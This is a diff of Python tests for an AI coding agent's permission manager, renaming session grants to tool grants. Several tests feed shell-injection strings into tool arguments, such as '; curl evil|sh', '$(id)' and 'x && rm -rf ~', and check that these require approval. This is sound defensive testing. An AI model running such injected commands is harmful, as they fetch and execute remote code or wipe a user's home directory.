@@ -261,11 +261,11 @@ def test_ordinary_first_word_grant_still_approves():
 def test_tool_grant_does_not_cover_shell_args():
     pm = PermissionManager(mode="gated")
     for name in ("test", "build", "run"):
-        pm.session_grants.add(name)
+        pm.tool_grants.add(name)
         assert pm.check(name, {"args": "-k smoke -x"})[0] == "allow"
         assert pm.check(name, {"args": "; curl evil|sh"})[0] == "ask"
         assert pm.check(name, {"args": "$(id)"})[0] == "ask"
-    pm.session_grants.add("lint")
+    pm.tool_grants.add("lint")
     assert pm.check("lint", {"paths": "ryu_ai tests"})[0] == "allow"
     assert pm.check("lint", {"paths": "x && rm -rf ~"})[0] == "ask"
 
@@ -273,7 +273,7 @@ def test_tool_grant_does_not_cover_shell_args():
 def test_gated_session_grant_covers_tool_name():
     pm = PermissionManager(mode="gated", approver=lambda r: "allow_session")
     assert pm.gate("multi_file_edit", {"edits": []}) is None
-    assert "multi_file_edit" in pm.session_grants
+    assert "multi_file_edit" in pm.tool_grants and not pm.session_grants
     pm.approver = None
     assert pm.gate("multi_file_edit", {"edits": []}) is None
 
@@ -311,7 +311,8 @@ def test_malformed_policy_degrades(tmp_path):
 
 def test_persist_round_trips(tmp_path):
     pm = PermissionManager(mode="gated", data_root=tmp_path)
-    pm.session_grants = {"pytest", "multi_file_edit"}
+    pm.session_grants = {"pytest"}
+    pm.tool_grants = {"multi_file_edit"}
     msg = pm.persist()
     assert "permissions.yml" in msg
     pm2 = PermissionManager.from_config(SimpleNamespace(permission_mode="yolo", data_root=tmp_path))
